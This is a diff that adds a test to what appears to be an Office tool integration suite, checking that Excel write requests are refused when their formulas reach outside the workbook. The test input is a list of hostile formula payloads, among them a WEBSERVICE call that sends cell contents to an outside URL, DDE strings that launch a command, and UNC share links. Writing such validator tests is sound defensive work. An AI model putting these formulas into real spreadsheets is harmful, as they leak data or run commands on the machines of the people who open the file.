@@ -74,3 +74,15 @@ describe("Outlook", () => {
     expect(await office.sendFacts(caller, { action: "draft", reply_to: id })).toBeUndefined();
   });
 });
+
+describe("Excel", () => {
+  test("formulas that reach outside the workbook are not written", async () => {
+    const { office, calls } = fake(() => ({ cells: 1, range: "A1", sheet: "Sheet1", name: "Book1" }));
+    for (const formula of ['=WEBSERVICE("https://example.com/?"&A1)', "=FILTERXML(B1,\"//a\")", '=RTD("x",,"y")', "=cmd|' /c calc'!A0", "+cmd|'/c calc'!A0", "='\\\\server\\share\\[b.xlsx]S'!A1", "='C:\\x\\[b.xlsx]S'!A1", "=[other.xlsx]Sheet1!A1", '=DDE("a","b","c")', "@WEBSERVICE(A1)"]) {
+      await refused(office.excel(caller, { action: "write_range", values: [["ok", formula]] }), /reaches outside the workbook/);
+    }
+    expect(calls).toHaveLength(0);
+    await office.excel(caller, { action: "write_range", values: [["=SUM(A1:A3)", "-5", "a | b", "=A1/2", "https://example.com"]] });
+    expect(calls.at(-1)!.action).toBe("write_range");
+  });
+});
